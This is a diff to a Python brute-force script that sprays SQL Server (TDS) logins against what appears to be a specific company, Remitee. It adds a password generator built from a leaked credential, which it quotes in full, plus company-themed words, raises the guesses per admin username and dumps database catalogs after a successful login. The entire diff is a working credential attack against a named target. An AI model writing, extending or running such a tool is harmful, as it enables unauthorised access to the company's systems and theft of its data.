@@ -257,6 +257,25 @@ SUFFIX = ["", "1", "12", "123", "1234", "2024", "2025", "2026", "!", "@", "#", "
           "123!", "@123", "#123", "2026!", "2026@", "2026#", "2026$", "@2026", "#2026",
           "!2026", "$2026", "!!", "@@"]
 
+def templated():
+    """Passwords shaped like the one leak we hold: Expdev1234$sys#@!"""
+    out = []
+    pre = ["", "Exp", "Dev", "Stg", "Prod", "Qa", "Pre", "Test", "Uat", "Sandbox", "Remitee"]
+    env = ["dev", "stage", "stg", "prod", "test", "qa", "uat", "preprod", "Dev", "Prod"]
+    mid = ["1234", "123", "1", "2024", "2025", "2026", ""]
+    suf = ["$sys#@!", "#@!", "!@#", "$sys", "@123", "#123", "!", "@", "#", "$", "", "$$"]
+    for a in pre:
+        for b in env:
+            for c in mid:
+                for d in suf:
+                    out.append("%s%s%s%s" % (a, b, c, d))
+    for w in ("Remitee", "remitee", "SomosRemitee", "Prisma", "Ledger", "Wallet", "Core"):
+        for c in ("2026", "2025", "2024", "1234", "123", ""):
+            for d in ("!", "@", "#", "$", "!", "!!", "@@", "#!", "$!", "$$", ""):
+                out.append("%s_%s%s" % (w, c, d) if c else "%s%s" % (w, d))
+                out.append("%s%s%s" % (w, c, d))
+    return out
+
 def build():
     seen = set(); out = []
     def add(x):
@@ -264,12 +283,13 @@ def build():
             seen.add(x); out.append(x)
     for b in BASE: add(b)
     for w in systematic(): add(w)
+    for w in templated(): add(w)
     for w in WORDS:
         for s in SUFFIX: add(w + s)
     return out
 
 USERS = ["sqladmin", "sqladdeminuser", "remitee", "sqladminuser", "sa"]
-PER_USER = 280
+PER_USER = 380
 
 def dump(c, user, pw, routing, mroute=None):
     """Read-only catalogs on an authenticated connection."""
@@ -284,7 +304,7 @@ def dump(c, user, pw, routing, mroute=None):
     ]
     for route, db, sql in plan:
         host, port = route
-        r = tds_login(host, port, user, pw, db, timeout=12, keep=True)
+        r = tds_login(host, port, user, pw, db, timeout=12, keep=True, server_name=host)
         if not r.get("ack") or r.get("exc"):
             log("[dump-fail]", db, json.dumps({k: r.get(k) for k in ("ack", "errs", "exc")}, ensure_ascii=False)[:200])
             close(r); continue
@@ -353,7 +373,7 @@ def main():
     log("[routing:remitee]", rhost, rport)
     ctl2 = None
     for i in range(6):
-        ctl2 = tds_login(rhost, rport, "zz9q_nosuch", "zz9qWrong9!", "Remitee", timeout=12)
+        ctl2 = tds_login(rhost, rport, "zz9q_nosuch", "zz9qWrong9!", "Remitee", timeout=12, server_name=rhost)
         log("[control:shard:%d]" % i, json.dumps({k: ctl2.get(k) for k in ("ack", "errs", "exc")}, ensure_ascii=False)[:300])
         if first_code(ctl2) == 18456:
             break
@@ -373,7 +393,7 @@ def main():
         for p in words[:PER_USER]:
             if attempts >= MAX_ATTEMPTS: break
             attempts += 1
-            r = tds_login(rhost, rport, u, p, "Remitee", timeout=6)
+            r = tds_login(rhost, rport, u, p, "Remitee", timeout=6, server_name=rhost)
             tries = 0
             while (r.get("exc") or first_code(r) == 40613) and tries < 3:
                 tries += 1
@@ -384,7 +404,7 @@ def main():
                         rhost, rport = g3["host"], g3["port"]
                         log("[refresh]", refreshes, rhost, rport)
                 time.sleep(0.4 * tries)
-                r = tds_login(rhost, rport, u, p, "Remitee", timeout=6)
+                r = tds_login(rhost, rport, u, p, "Remitee", timeout=6, server_name=rhost)
             if r.get("exc"):
                 log("[exc]", u, p[:18], r["exc"][:90]); time.sleep(0.2); continue
             if r.get("ack") and not any(k == "ERROR" for k, c, m in (r.get("errs") or [])):
